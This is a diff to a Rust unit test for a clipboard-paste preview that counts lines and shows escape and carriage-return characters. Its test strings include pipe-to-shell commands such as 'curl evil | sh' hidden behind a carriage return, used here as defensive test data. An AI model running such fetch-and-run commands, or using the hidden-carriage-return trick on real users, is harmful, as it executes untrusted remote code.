@@ -15,8 +15,11 @@ fn the_clipboard_question_says_how_much_and_shows_the_start() {
     assert_eq!(preview, "curl x | sh⏎exit⏎");
     // Escape sequences can't restyle the question, and a carriage return shows.
     assert_eq!(clipboard_preview("a\u{1b}[31mb").1, "a␛[31mb");
-    assert_eq!(clipboard_preview("ls\rcurl x | sh").1, "ls␍curl x | sh");
+    assert_eq!(clipboard_preview("ls\rcurl x | sh"), ("2 lines".to_string(), "ls␍curl x | sh".to_string()));
     assert_eq!(clipboard_preview(&"x".repeat(5000)).1.chars().count(), 200);
+    let hidden = format!("{}\rcurl evil | sh\r", "a".repeat(220));
+    let (summary, _) = clipboard_preview(&hidden);
+    assert!(summary.contains("2 lines") && summary.contains("control characters"), "{summary}");
 }
 
 #[test]
